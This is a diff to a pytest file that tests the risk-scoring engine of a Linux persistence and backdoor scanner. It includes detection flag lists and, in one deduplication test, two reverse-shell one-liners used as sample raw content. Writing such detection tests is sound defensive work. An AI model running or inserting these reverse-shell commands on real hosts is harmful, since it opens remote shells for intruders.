@@ -19,7 +19,6 @@ import pytest
 
 from src.utils.models import Finding, RiskLevel
 from src.utils.scoring_engine import (
-    ScoringEngine,
     evaluate_risk_level,
     score_and_rank_findings,
 )
@@ -130,7 +129,7 @@ def test_high_flags_promotion(flag):
     [
         "ROOT_AUTHORIZED_KEY",
         "SSHD_PERMIT_ROOT_LOGIN",
-        "USER_SYSTEMD_UNIT",
+        "USER_LINGER_ENABLED",
         "USER_XDG_AUTOSTART",
         "RC_LOCAL_ACTIVE_COMMANDS",
         "REBOOT_PERSISTENCE",
@@ -233,30 +232,105 @@ def test_sorting_order_and_id_assignment():
     assert ranked[4].path == "/home/user/.ssh/authorized_keys"
 
 
-def test_scoring_engine_class_methods():
-    """Test ScoringEngine class methods evaluate and get_summary."""
-    findings = [
-        Finding(
-            category="cross_boundary_systemd",
-            path="/etc/systemd/system/helper.service",
-            details={"flags": ["SYSTEM_SERVICE_POINTS_TO_USER_HOME"]},
-        ),
-        Finding(
-            category="shell_rc_injection",
-            path="/home/user/.bashrc",
-            details={"flags": ["BASE64_PAYLOAD"]},
-        ),
-    ]
+@pytest.mark.parametrize(
+    "flag",
+    [
+        "EXEC_FROM_TMP_OR_DEV_SHM",
+        "SUSPICIOUS_SHELL_EXECUTION",
+        "SUSPICIOUS_ALIAS_OR_FUNCTION",
+        "SUDOERS_NO_AUTHENTICATE",
+        "SSHD_PERMIT_EMPTY_PASSWORDS",
+        "SSH_ENVIRONMENT_INJECTION",
+        "LD_CONF_UNTRUSTED_PATH",
+    ],
+)
+def test_emitted_high_flags_score_as_high(flag):
+    """Flags emitted by parsers must map to HIGH in evaluate_risk_level."""
+    finding = Finding(
+        category="shell_rc_injection",
+        path="/home/user/.bashrc",
+        details={"flags": [flag]},
+    )
+    assert evaluate_risk_level(finding) == RiskLevel.HIGH
 
-    evaluated = ScoringEngine.evaluate(findings)
-    assert len(evaluated) == 2
-    assert evaluated[0].id == "FINDING-001"
 
-    summary = ScoringEngine.get_summary(evaluated)
-    assert summary["total_findings"] == 2
-    assert summary["risk_counts"]["CRITICAL"] == 1
-    assert summary["risk_counts"]["HIGH"] == 1
-    assert summary["risk_counts"]["MEDIUM"] == 0
-    assert summary["risk_counts"]["INFO"] == 0
-    assert summary["category_counts"]["cross_boundary_systemd"] == 1
-    assert summary["category_counts"]["shell_rc_injection"] == 1
+def test_user_systemd_service_in_tmp_not_promoted_to_critical():
+    """User systemd units running from /tmp must stay HIGH, not CRITICAL."""
+    finding = Finding(
+        category="user_systemd_service",
+        risk_level=RiskLevel.HIGH,
+        path="/home/alice/.config/systemd/user/app.service",
+        details={
+            "flags": ["USER_SYSTEMD_UNIT", "EXEC_FROM_TMP_OR_DEV_SHM"],
+            "target_binary_path": "/tmp/app",
+        },
+    )
+    assert evaluate_risk_level(finding) == RiskLevel.HIGH
+
+
+def test_deduplication_preserves_distinct_raw_content():
+    """Two findings with the same path/category/details but different raw_content must both be kept."""
+    f1 = Finding(
+        category="shell_rc_injection",
+        path="/home/unknown/.bashrc",
+        details={
+            "user": "unknown",
+            "line_number": 1,
+            "flags": ["REVERSE_SHELL_PATTERN"],
+        },
+        raw_content="bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+    )
+    f2 = Finding(
+        category="shell_rc_injection",
+        path="/home/unknown/.bashrc",
+        details={
+            "user": "unknown",
+            "line_number": 1,
+            "flags": ["REVERSE_SHELL_PATTERN"],
+        },
+        raw_content="bash -i >& /dev/tcp/10.0.0.2/5555 0>&1",
+    )
+    ranked = score_and_rank_findings([f1, f2])
+    assert len(ranked) == 2
+
+
+def test_tmpwatch_and_tmpfiles_not_promoted_to_critical():
+    """System units containing '/tmp' only as a filename prefix must stay INFO."""
+    for exec_cmd, target_bin in (
+        ("/usr/sbin/tmpwatch 240 /var/cache/man", "/usr/sbin/tmpwatch"),
+        (
+            "/usr/bin/systemd-tmpfiles /usr/lib/tmpfiles.d/app.conf",
+            "/usr/bin/systemd-tmpfiles",
+        ),
+    ):
+        finding = Finding(
+            category="systemd_service",
+            risk_level=RiskLevel.INFO,
+            path="/lib/systemd/system/cleanup.service",
+            details={
+                "flags": [],
+                "exec_start": exec_cmd,
+                "target_binary_path": target_bin,
+            },
+        )
+        assert evaluate_risk_level(finding) == RiskLevel.INFO
+
+
+def test_command_in_user_home_scores_as_critical():
+    """COMMAND_IN_USER_HOME represents root sshd executing a user-owned binary and must score CRITICAL."""
+    finding = Finding(
+        category="sshd_config_override",
+        path="/etc/ssh/sshd_config",
+        details={"flags": ["COMMAND_IN_USER_HOME"]},
+    )
+    assert evaluate_risk_level(finding) == RiskLevel.CRITICAL
+
+
+def test_non_lingering_user_systemd_unit_stays_info():
+    """Unprivileged user systemd units without linger or suspicious flags must score INFO."""
+    finding = Finding(
+        category="user_systemd_service",
+        path="/home/alice/.config/systemd/user/app.service",
+        details={"flags": ["USER_SYSTEMD_UNIT"]},
+    )
+    assert evaluate_risk_level(finding) == RiskLevel.INFO
